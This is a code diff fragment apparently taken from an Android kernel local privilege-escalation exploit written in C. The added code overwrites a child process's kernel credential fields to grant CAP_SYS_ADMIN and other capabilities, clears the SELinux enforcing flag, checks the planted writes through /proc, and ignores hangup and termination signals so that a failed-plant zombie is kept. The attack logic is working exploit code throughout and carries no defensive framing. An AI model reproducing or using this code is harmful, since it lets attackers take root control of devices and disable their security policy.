+            run_plant(R + 40, 3, &s, raw, evs);
+            g_pc_delta_mode = 0;
+            if (!s.ok)
+                continue;
+            base = s.V & ~0x1fffULL;
+            logf("[+] caps scratch node=%#llx base=%#llx mask=%#llx "
+                 "b18=%d b19=%d b21=%d\n",
+                 s.V + NODE_OFF, base, base + 0x1fe7ULL,
+                 (int)((base >> 18) & 1), (int)((base >> 19) & 1),
+                 (int)((base >> 21) & 1));
+            /*
+             * bit 18 = CAP_SYS_CHROOT, bit 21 = CAP_SYS_ADMIN (both are
+             * required by mntns_install()), bit 19 = CAP_SYS_PTRACE
+             * (magiskd reads /proc/<app>/cwd under hidepid=invisible).
+             */
+            if (((base >> 18) & 1ULL) && ((base >> 19) & 1ULL) &&
+                ((base >> 21) & 1ULL)) {
+                X = base + 0x1fe7ULL;
+                inh_ok = 1;
+            }
+        }
+        logf("[+] caps scratch %s X=%#llx\n", inh_ok ? "OK" : "FAILED", X);
+        g_rb_right = rchild_saved;
+
+        /* (3) With X held, write all three sets in NON-delta mode.  Reusing
+         *     the same X makes cap_inheritable, cap_permitted and
+         *     cap_ambient identical, so the ambient invariant (ambient
+         *     subset of permitted & inheritable) holds and exec is allowed.
+         *     A delta-mode plant stores the target address instead of X;
+         *     the normal non-delta path stores X with the low rb_node
+         *     colour bits cleared.  With `rchild` the right-child branch
+         *     keeps those bits (bit 0 = CAP_CHOWN), and ambient can be
+         *     skipped because cleared securebits makes the root-exec path
+         *     use cap_bset | cap_inheritable. */
+        if (inh_ok) {
+            g_pc_delta_mode = 0;
+            g_plant_pc = X;
+            for (int a = 0; a < 10 && !inh2_ok; a++) {
+                struct plant_res s;
+
+                memset(&s, 0, sizeof(s));
+                logf("[+] caps inh attempt %d (cred+40)\n", a + 1);
+                run_plant(R + 40, 6, &s, raw, evs);
+                inh2_ok = s.ok;
+            }
+            dump_child_caps("after-inh", C);
+            for (int a = 0; a < 10 && !perm_ok; a++) {
+                struct plant_res s;
+
+                memset(&s, 0, sizeof(s));
+                logf("[+] caps permitted attempt %d (cred+48)\n", a + 1);
+                run_plant(R + 48, 7, &s, raw, evs);
+                perm_ok = s.ok;
+            }
+            dump_child_caps("after-perm", C);
+            if (!rchild_saved) {
+                for (int a = 0; a < 10 && !amb_ok; a++) {
+                    struct plant_res s;
+
+                    memset(&s, 0, sizeof(s));
+                    logf("[+] caps ambient attempt %d (cred+72)\n", a + 1);
+                    run_plant(R + 72, 8, &s, raw, evs);
+                    amb_ok = s.ok;
+                }
+            } else {
+                /* securebits == 0 -> exec uses cap_bset | cap_inheritable. */
+                amb_ok = 1;
+            }
+            dump_child_caps("after-amb", C);
+        }
+
+        g_rb_right = 0;
+        g_plant_pc = saved_pc;
+        logf("[+] caps setup sb=%d bset=%d scratch=%d inh=%d perm=%d "
+             "amb=%d X=%#llx\n",
+             sb_ok, bset_ok, inh_ok, inh2_ok, perm_ok, amb_ok, X);
+    }
+
+    /*
+     * Best-effort second write: clear selinux_state.enforcing.  The same
+     * 8-byte word also holds checkreqprot/initialized/policycap[0..4], so
+     * immediately follow it with a 0x01 write at state+2 to mark the
+     * policy initialized again (enforcing stays 0).  The policy/avc
+     * pointers at offset >=16 are never touched.
+     */
+    if (g_slide && (!cred_only || cap_mode) && read_enforce() != 0) {
+        logf("[+] clearing SELinux enforcing flag\n");
+        if (zero_selinux(raw, evs) == 0) {
+            logf("[+] SELINUX_PERMISSIVE_OK\n");
+            (void)restore_initialized(raw, evs);
+        }
+        logf("[+] selinux enforce now=%d\n", read_enforce());
+    } else if (g_slide && (!cred_only || cap_mode) && read_enforce() == 0 &&
+               !selinux_initialized_probe()) {
+        /* Already permissive (e.g. a prior se run): just re-mark initialized. */
+        (void)restore_initialized(raw, evs);
+    }
+
+    /*
+     * Ground truth: read the child's cred directly from /proc before waking
+     * it.  This is independent of setuid()/execve() and shows whether the
+     * planted writes actually landed in the cred.
+     */
+    {
+        char path[64], b[8192];
+        int f;
+
+        snprintf(path, sizeof(path), "/proc/%d/status", (int)C);
+        f = open(path, O_RDONLY);
+        if (f >= 0) {
+            ssize_t n = read(f, b, sizeof(b) - 1);
+
+            close(f);
+            if (n > 0) {
+                char *p = b;
+
+                b[n] = 0;
+                while (p && *p) {
+                    char *nl = strchr(p, '\n');
+
+                    if (nl)
+                        *nl = 0;
+                    if (!strncmp(p, "Cap", 3))
+                        logf("[cred-now] %s\n", p);
+                    p = nl ? nl + 1 : NULL;
+                }
+            }
+        }
+    }
+
     logf("[+] cred write landed, waking child\n");
 
     if (write(go_fd, "A", 1) != 1)
@@ -1627,6 +2398,13 @@ static int worker_main(int argc, char **argv)
 int main(int argc, char **argv)
 {
     (void)signal(SIGPIPE, SIG_IGN);
+    /*
+     * A parked run deliberately holds a failed-plant zombie.  Ignore the
+     * terminal hangup/termination an adb shell sends on teardown so parking
+     * actually keeps the zombie from being reaped; reboot is the safe exit.
+     */
+    (void)signal(SIGHUP, SIG_IGN);
+    (void)signal(SIGTERM, SIG_IGN);
     (void)signal(SIGCHLD, SIG_DFL);
     /* Empty argv is the exec target used by the victim and the cred child. */
     if (argc > 0 && argv[0] && argv[0][0] == '\0')
